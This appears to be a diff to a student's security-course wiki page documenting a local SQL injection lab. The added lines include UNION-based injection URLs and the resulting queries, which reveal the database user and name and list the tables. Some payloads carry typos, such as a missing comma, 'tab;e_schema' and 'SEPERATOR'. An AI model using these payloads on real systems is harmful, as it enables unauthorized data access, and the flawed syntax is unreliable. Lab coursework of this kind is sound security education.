@@ -1,6 +1,7 @@
 Table of Contents:
 * Intro
   * [Overview and Goals](#overview-and-goals)
+  * [Resources](#resources)
 * Technical Content
   * [Mysqld configuration on Kali](#mysqld-configuration-on-kali)
   * [Deliverables](#deliverables)
@@ -8,6 +9,7 @@ Table of Contents:
     * [2. Error Condition When Number of Columns are Exceeded](#2--error-condition-when-number-of-columns-are-exceeded)
     * [3. A Union Select That Displays Your Own Value for Login Name and Password](https://github.com/rune-seregina/sec335-sp26/wiki/Mod-9-%E2%80%90--SQLi-Review/_edit#3--a-union-select-that-displays-your-own-value-for-login-name-and-password)
     * [4. Another Union That Displays the MySQL User and Database](#4--another-union-that-displays-the-mysql-user-and-database)
+    * [5. A Union That Dumps All the Tables In the Current Database](#5--a-union-that-dumps-all-the-tables-in-the-current-database)
 * Conclusion
   * [Troubleshooting](#troubleshooting)
   * [Reflection](#reflection)
@@ -18,6 +20,7 @@ While I have practiced a little bit of SQL injection in SEC260, but I need to ge
 #### Resources
 * https://www.w3schools.com/sql/sql_injection.asp
 * https://portswigger.net/web-security/sql-injection/union-attacks
+* https://www.geeksforgeeks.org/sql/mysql-group_concat-function/
 ***
 #### Mysqld configuration on Kali
 * Luckily, mysqld was already installed
@@ -57,11 +60,26 @@ While I have practiced a little bit of SQL injection in SEC260, but I need to ge
     * For the second column, instead of giving a number value, I give the string "rune" for username.
     * For the third column, instead of giving a number value, I give the string "something" for password.
 * #### 4.  Another union that displays the mysql user and database
+  * `127.0.0.1:8090/Less-1/?id=-1' union all select 1user(),database()--+`
+  * `SELECT * FROM users WHERE id='-1' union all select 1,user(),database()--' LIMIT 0,1`
   * <img width="957" height="274" alt="image" src="https://github.com/user-attachments/assets/061f45f1-7e0b-4e94-aac7-5934af3c64a5" />
+    * Now that I know I can inject my own strings into the SQL, what if I tried something more helpful such as a function?
+    * I run the `user()` and `database()` functions to print the current user and database
+* #### 5.  A union that dumps all the tables in the current database
+  * `127.0.0.1:8090/Less-1/?id=-1' union all select 1, GROUP_CONCAT(table_name SEPERATOR ' | '), 3 FROM information_schema.tables where tab;e_schema='security'--+`
+  * `SELECT * FROM users WHERE id='-1' union all select 1, GROUP_CONCAT(table_name SEPERATOR ' | '), 3 FROM information_schema.tables where tab;e_schema='security' -- LIMIT 0,1 --' LIMIT 0,1`
+  * <img width="868" height="235" alt="image" src="https://github.com/user-attachments/assets/01e1eebb-dcaa-43b5-9a8c-e9847d813258" />
+    * This deliverable was quite difficult because the table only has three columns. The first one was selected because id is required. So I have only two inputs to work with and need to fit my commands into two more inputs.
+    * 
 
-* 5.  A union that dumps all the tables in the current database
 * 6.  A union that dumps all the usernames and passwords
 * 7.  Figure out how to run sqlmap against the vulnerable uri:  http://127.0.0.1:8090/Less-1?id=1
   * Run this using Medium Difficulty and Intermediate Enumeration.
   * Figure out how to dump the contents of the users table in the security database.
   * Provide a screenshot showing the results of dumping the user's table.
+***
+#### Troubleshooting
+I honestly struggled with this quite a bit. It is difficult to find good resources on SQL injection as it's usually an evil hacker activity. The syntax can be confusing to grasp and may be different depending on the situation so this is probably the hardest concept of the class for me. My troubleshooting included working with my classmates and the professor to find solutions.
+***
+#### Reflection
+Although it was hard, I am glad I got to get a lot more SQL practice as I am really not great at it.
